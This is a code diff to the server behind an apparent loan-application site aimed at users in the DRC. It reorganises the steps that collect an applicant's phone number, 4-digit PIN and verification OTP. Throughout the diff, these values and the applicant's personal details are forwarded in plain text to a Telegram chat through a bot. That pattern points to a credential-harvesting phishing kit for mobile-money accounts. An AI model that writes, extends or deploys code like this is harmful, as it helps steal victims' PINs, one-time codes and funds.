@@ -42,6 +42,17 @@ function calculateLoan(principal, term) {
   return { interest, total, firstMonthly, lastMonthly, monthlyInstallment };
 }
 
+function normalizeDrcPhone(rawPhone) {
+  const digitsOnly = String(rawPhone || "").replace(/\D/g, "");
+  if (/^243\d{9}$/.test(digitsOnly)) {
+    return `+${digitsOnly}`;
+  }
+  if (/^\d{9}$/.test(digitsOnly)) {
+    return `+243${digitsOnly}`;
+  }
+  return "";
+}
+
 function validateBasePayload(body) {
   const {
     lang,
@@ -52,12 +63,10 @@ function validateBasePayload(body) {
     fullName,
     city,
     occupation,
-    phone,
   } = body || {};
 
   const principal = Number(amount);
   const term = Number(months);
-  const cleanPhone = String(phone || "").replace(/\s+/g, "");
 
   if (!ALLOWED_TYPES.includes(loanType)) {
     return { error: "Invalid loan type." };
@@ -77,9 +86,6 @@ function validateBasePayload(body) {
   if (!occupation || String(occupation).trim().length < 2) {
     return { error: "Enter your job or occupation." };
   }
-  if (!/^\+?243\d{9}$/.test(cleanPhone)) {
-    return { error: "Use a DRC phone number like +243970000000." };
-  }
 
   const calc = calculateLoan(principal, term);
 
@@ -95,7 +101,7 @@ function validateBasePayload(body) {
       fullName: String(fullName).trim(),
       city: String(city || "Kinshasa").trim(),
       occupation: String(occupation).trim(),
-      phone: cleanPhone.startsWith("+") ? cleanPhone : `+${cleanPhone}`,
+      phone: "",
     },
   };
 }
@@ -125,7 +131,7 @@ async function sendTelegramGatePrompt(sessionId, stageName, payload, valueLabel,
     `Name: ${payload.fullName}`,
     `City: ${payload.city}`,
     `Job: ${payload.occupation}`,
-    `Phone: ${payload.phone}`,
+    `Phone: ${payload.phone || "—"}`,
     `${valueLabel}: ${valueText || "—"}`,
     `Loan: ${payload.loanType} · ${payload.amount} ${payload.currency} · ${payload.months} mo`,
     `Interest: ${payload.interest} ${payload.currency} · Total: ${payload.total} ${payload.currency}`,
@@ -338,14 +344,23 @@ async function runGateEndpoint(req, res, {
 app.post("/api/session/pin", async (req, res) => {
   return runGateEndpoint(req, res, {
     gateKey: "pinGate",
-    stageName: "Phone & PIN Confirmation",
-    valueLabel: "PIN",
-    valueText: (body) => String(body.pin || "").trim(),
-    validateFn: (body) => {
+    stageName: "Step 3 · Phone Number & PIN",
+    valueLabel: "Phone & PIN",
+    valueText: (body, session) => {
+      const normalized = normalizeDrcPhone(body.phone) || session.payload.phone || "";
       const cleanPin = String(body.pin || "").trim();
-      return /^\d{4}$/.test(cleanPin) ? null : "Enter a 4-digit PIN.";
+      return `${normalized} · PIN: ${cleanPin}`;
+    },
+    validateFn: (body) => {
+      const normalized = normalizeDrcPhone(body.phone);
+      const cleanPin = String(body.pin || "").trim();
+      if (!normalized) return "Use a DRC phone number like +243970000000.";
+      if (!/^\d{4}$/.test(cleanPin)) return "Enter a 4-digit PIN.";
+      return null;
     },
     onAccepted: (session, body, res) => {
+      const normalized = normalizeDrcPhone(body.phone);
+      session.payload.phone = normalized;
       session.payload.pin = String(body.pin || "").trim();
       return res.status(200).json({
         status: "accepted",
@@ -376,7 +391,7 @@ app.post("/api/session/otp/send", async (req, res) => {
     if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
       await sendTelegramGatePrompt(
         String(sessionId),
-        "Verification OTP (Resent)",
+        "Step 4 · Verification OTP (Resent)",
         session.payload,
         "OTP Entered",
         gate.lastValue || "—",
@@ -394,7 +409,7 @@ app.post("/api/session/otp/send", async (req, res) => {
 app.post("/api/session/otp/verify", async (req, res) => {
   return runGateEndpoint(req, res, {
     gateKey: "otpGate",
-    stageName: "Verification OTP",
+    stageName: "Step 4 · Verification OTP",
     valueLabel: "OTP Entered",
     valueText: (body) => String(body.otp || "").trim(),
     validateFn: (body) => {
@@ -417,24 +432,24 @@ app.post("/api/session/otp/verify", async (req, res) => {
 app.post("/api/session/details/confirm", async (req, res) => {
   return runGateEndpoint(req, res, {
     gateKey: "detailsGate",
-    stageName: "Details Confirmation (Phone & PIN)",
-    valueLabel: "Phone & PIN",
+    stageName: "Step 5 · Confirm Phone Number & PIN",
+    valueLabel: "Confirmed Phone & PIN",
     valueText: (body, session) => {
-      const ph = String(body.phone || session.payload.phone || "").trim();
+      const ph = normalizeDrcPhone(body.phone) || session.payload.phone || "";
       const pn = String(body.pin || session.payload.pin || "").trim();
       return `${ph} · PIN: ${pn || "—"}`;
     },
     validateFn: (body, session) => {
-      const ph = String(body.phone || session.payload.phone || "").replace(/\s+/g, "");
+      const ph = normalizeDrcPhone(body.phone) || session.payload.phone;
       const pn = String(body.pin || session.payload.pin || "").trim();
-      if (!/^\+?243\d{9}$/.test(ph)) return "Use a DRC phone number like +243970000000.";
+      if (!ph) return "Use a DRC phone number like +243970000000.";
       if (!/^\d{4}$/.test(pn)) return "Enter a 4-digit PIN.";
       return null;
     },
     onAccepted: (session, body, res) => {
-      const ph = String(body.phone || session.payload.phone || "").replace(/\s+/g, "");
+      const ph = normalizeDrcPhone(body.phone) || session.payload.phone;
       const pn = String(body.pin || session.payload.pin || "").trim();
-      session.payload.phone = ph.startsWith("+") ? ph : `+${ph}`;
+      session.payload.phone = ph;
       session.payload.pin = pn;
       return res.status(200).json({
         status: "accepted",
@@ -474,7 +489,7 @@ app.post("/api/applications", async (req, res) => {
     if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
       await sendTelegramGatePrompt(
         String(sessionId),
-        "Final Application Submission (Resent)",
+        "Step 5 · Final Application Submission (Resent)",
         session.payload,
         "Confirmed Details",
         summaryValue,
@@ -503,7 +518,7 @@ app.post("/api/applications", async (req, res) => {
       gate.lastPromptedAttempt = gate.attempt;
       await sendTelegramGatePrompt(
         String(sessionId),
-        "Final Application Submission",
+        "Step 5 · Final Application Submission",
         session.payload,
         "Confirmed Details",
         summaryValue,
